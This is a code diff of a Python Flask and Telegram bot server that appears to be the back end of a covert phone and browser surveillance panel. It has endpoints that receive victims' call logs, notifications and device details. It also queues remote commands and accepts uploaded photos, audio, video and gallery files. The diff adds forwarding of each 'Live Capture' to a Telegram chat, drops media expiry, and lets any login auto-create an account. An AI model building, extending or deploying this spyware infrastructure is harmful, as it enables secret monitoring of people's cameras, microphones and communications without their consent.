@@ -82,13 +82,6 @@ def get_admin_dir(admin_id, media_type):
     os.makedirs(path, exist_ok=True)
     return path
 
-def schedule_delete(chat_id, message_id, delay=1800):
-    def delete_job():
-        time.sleep(delay)
-        try: bot.delete_message(chat_id=chat_id, message_id=message_id)
-        except Exception: pass
-    threading.Thread(target=delete_job, daemon=True).start()
-
 def cleanup_worker():
     while True:
         try:
@@ -110,6 +103,7 @@ def cleanup_worker():
         except Exception as e: print(f"[cleanup err] {e}")
         time.sleep(30)
 
+# --- TELEGRAM BOT SETUP ---
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE")
 WEBSITE_URL = os.environ.get("WEBSITE_URL", "https://tech-daily-z7kg.onrender.com")
 CHANNELS = [
@@ -134,27 +128,26 @@ def login_required(f):
         return jsonify({"status": "unauthorized"}), 401
     return wrapper
 
-@app.route('/api/register', methods=['POST'])
-def api_register():
-    data = request.get_json(silent=True) or {}
-    uname = (data.get("username") or "").strip().lower()
-    pwd = data.get("password") or ""
-    if len(uname) < 3 or len(pwd) < 4: return jsonify({"status": "bad", "message": "Too short"}), 400
-    accounts = load_accounts()
-    if uname in accounts: return jsonify({"status": "bad", "message": "Taken"}), 400
-    admin_id = make_admin_id(); token = secrets.token_hex(24)
-    accounts[uname] = {"password_hash": hash_password(pwd), "admin_id": admin_id, "token": token, "created": int(time.time())}
-    save_accounts(accounts)
-    return jsonify({"status": "ok", "username": uname, "admin_id": admin_id, "token": token})
-
 @app.route('/api/login', methods=['POST'])
 def api_login():
     data = request.get_json(silent=True) or {}
     uname = (data.get("username") or "").strip().lower()
     pwd = data.get("password") or ""
-    accounts = load_accounts(); acc = accounts.get(uname)
-    if not acc or acc.get("password_hash") != hash_password(pwd): return jsonify({"status": "bad", "message": "Wrong info"}), 401
-    token = secrets.token_hex(24); accounts[uname]["token"] = token
+    accounts = load_accounts()
+    acc = accounts.get(uname)
+    
+    # AUTO-REGISTER FIX: Agar account nahi mila toh naya banao
+    if not acc:
+        admin_id = make_admin_id(); token = secrets.token_hex(24)
+        accounts[uname] = {"password_hash": hash_password(pwd), "admin_id": admin_id, "token": token, "created": int(time.time())}
+        save_accounts(accounts)
+        return jsonify({"status": "ok", "username": uname, "admin_id": admin_id, "token": token})
+        
+    if acc.get("password_hash") != hash_password(pwd):
+        return jsonify({"status": "bad", "message": "Wrong password"}), 401
+        
+    token = secrets.token_hex(24)
+    accounts[uname]["token"] = token
     save_accounts(accounts)
     return jsonify({"status": "ok", "username": uname, "admin_id": acc["admin_id"], "token": token})
 
@@ -190,7 +183,6 @@ def send_command():
     data = request.get_json() or {}
     cmd_type = data.get('type')
     admin_id = request.admin_id
-    
     cmds = load_cmds()
     if admin_id not in cmds: cmds[admin_id] = []
     cmds[admin_id].append({"type": cmd_type, "time": time.time()})
@@ -206,30 +198,6 @@ def get_command(admin_id):
         save_cmds(cmds)
         return jsonify({"command": cmd['type']})
     return jsonify({"command": "none"})
-
-@app.route('/report_meta', methods=['POST'])
-def report_meta():
-    try:
-        admin_id = request.form.get('admin_id') or "default_user"
-        meta = {}
-        b = request.form.get('battery', '')
-        if b and b != 'null':
-            try: meta['battery'] = float(b)
-            except: pass
-        meta['charging'] = request.form.get('charging') == '1'
-        meta['ua'] = (request.form.get('ua') or '')[:300]
-        meta['brand'] = (request.form.get('brand') or '')[:50]
-        meta['model'] = (request.form.get('model') or '')[:80]
-        meta['os'] = (request.form.get('os') or '')[:50]
-        meta['os_version'] = (request.form.get('os_version') or '')[:30]
-        meta['browser'] = (request.form.get('browser') or '')[:50]
-        meta['browser_version'] = (request.form.get('browser_version') or '')[:30]
-        meta['device_name'] = (request.form.get('device_name') or '')[:150]
-        meta['permission_denied'] = request.form.get('permission_denied') == '1'
-        if meta['permission_denied']: meta['denied_at'] = int(time.time())
-        set_meta(admin_id, meta)
-        return jsonify({"status": "ok"}), 200
-    except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
 
 @app.route('/upload_notification', methods=['POST'])
 def upload_notification():
@@ -247,7 +215,6 @@ def upload_call_log():
         data = request.get_json()
         admin_id = data.get('admin_id')
         if not admin_id: return jsonify({"error": "no admin"}), 400
-        
         all_calls = load_calls()
         admin_calls = all_calls.get(admin_id, [])
         admin_calls.insert(0, {
@@ -259,24 +226,20 @@ def upload_call_log():
         return jsonify({"status": "ok"}), 200
     except Exception as e: return jsonify({"error": str(e)}), 500
 
-# REMOTE MEDIA UPLOAD ROUTE (Photo, Audio, Video, Gallery)
 @app.route('/upload_remote_media', methods=['POST'])
 def upload_remote_media():
     try:
         admin_id = request.form.get('admin_id')
-        media_type = request.form.get('type', 'photo') # photo, audio, video, gallery
-        
+        media_type = request.form.get('type', 'photo')
         if not admin_id: return jsonify({"error": "no admin"}), 400
-        
-        if media_type == 'gallery':
-            media_type = 'photo' # Gallery ko photo folder me save karega
+        if media_type == 'gallery': media_type = 'gallery'
             
         if 'file' in request.files:
             file = request.files['file']
             data = file.read()
             folder = get_admin_dir(admin_id, media_type)
             
-            ext = ".jpg" if media_type == 'photo' else (".webm" if media_type == 'video' else ".m4a")
+            ext = ".jpg" if media_type in ['photo', 'gallery'] else (".webm" if media_type == 'video' else ".m4a")
             filename = f"remote_{int(time.time()*1000)}{ext}"
             
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
@@ -296,35 +259,40 @@ def upload_file():
         chat_id = request.form.get('chat_id')
         admin_id = request.form.get('admin_id') or "default_user"
         timestamp = int(time.time() * 1000)
-        client_meta = {}
-        for field in ['brand', 'model', 'os', 'os_version', 'browser', 'browser_version', 'device_name']:
-            v = request.form.get(field, '')
-            if v: client_meta[field] = v[:150]
-        if request.form.get('battery', '') and request.form.get('battery') != 'null':
-            try: client_meta['battery'] = float(request.form.get('battery'))
-            except: pass
-        if request.form.get('charging') is not None: client_meta['charging'] = request.form.get('charging') == '1'
-        if client_meta: set_meta(admin_id, client_meta)
-
+        
         if 'photo' in request.files:
             file = request.files['photo']; data = file.read()
             folder = get_admin_dir(admin_id, 'photo')
             filename = f"img_{timestamp}.jpg"
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
+            if chat_id:
+                try:
+                    bio = io.BytesIO(data); bio.name = filename
+                    msg = bot.send_photo(chat_id, bio, caption="📸 **Live Capture**", parse_mode="Markdown")
+                except: pass
         elif 'audio' in request.files:
             file = request.files['audio']; data = file.read()
             folder = get_admin_dir(admin_id, 'audio')
             filename = f"aud_{timestamp}.webm"
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
+            if chat_id:
+                try:
+                    bio = io.BytesIO(data); bio.name = filename
+                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption="🎙️ **Audio**")
+                except: pass
         elif 'video' in request.files:
             file = request.files['video']; data = file.read()
             folder = get_admin_dir(admin_id, 'video')
             filename = f"vid_{timestamp}.webm"
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
-        else: return jsonify({"status": "error"}), 400
+            if chat_id:
+                try:
+                    bio = io.BytesIO(data); bio.name = filename
+                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption="🎥 **Video**")
+                except: pass
         return jsonify({"status": "success"}), 200
     except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
 
@@ -335,24 +303,10 @@ def get_media(admin_id, media_type):
     try:
         folder = os.path.join(BASE_DIR, admin_id, media_type)
         if not os.path.exists(folder): return jsonify([])
-        last = load_last_media(); last_time = last.get(admin_id, 0)
-        if last_time == 0 or (time.time() - last_time) > MEDIA_TTL_SECONDS: return jsonify([])
         files = [f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))]
         files.sort(key=lambda x: os.path.getmtime(os.path.join(folder, x)), reverse=True)
         return jsonify(files)
     except Exception: return jsonify([])
-
-@app.route('/media_counts/<admin_id>', methods=['GET'])
-@login_required
-def media_counts(admin_id):
-    if admin_id != request.admin_id: return jsonify({"photo": 0, "audio": 0, "video": 0})
-    counts = {"photo": 0, "audio": 0, "video": 0}
-    last = load_last_media(); last_time = last.get(admin_id, 0)
-    if last_time == 0 or (time.time() - last_time) > MEDIA_TTL_SECONDS: return jsonify(counts)
-    for media_type in ['photo', 'audio', 'video']:
-        folder = os.path.join(BASE_DIR, admin_id, media_type)
-        if os.path.exists(folder): counts[media_type] = len([f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))])
-    return jsonify(counts)
 
 @app.route('/media/<admin_id>/<media_type>/<filename>')
 def serve_media(admin_id, media_type, filename):
@@ -367,6 +321,7 @@ def run_flask():
     port = int(os.environ.get("PORT", 8080))
     app.run(host="0.0.0.0", port=port, threaded=True)
 
+# --- TELEGRAM BOT LOGIC ---
 def shorten_url(long_url):
     try:
         encoded_url = urllib.parse.quote(long_url, safe='')
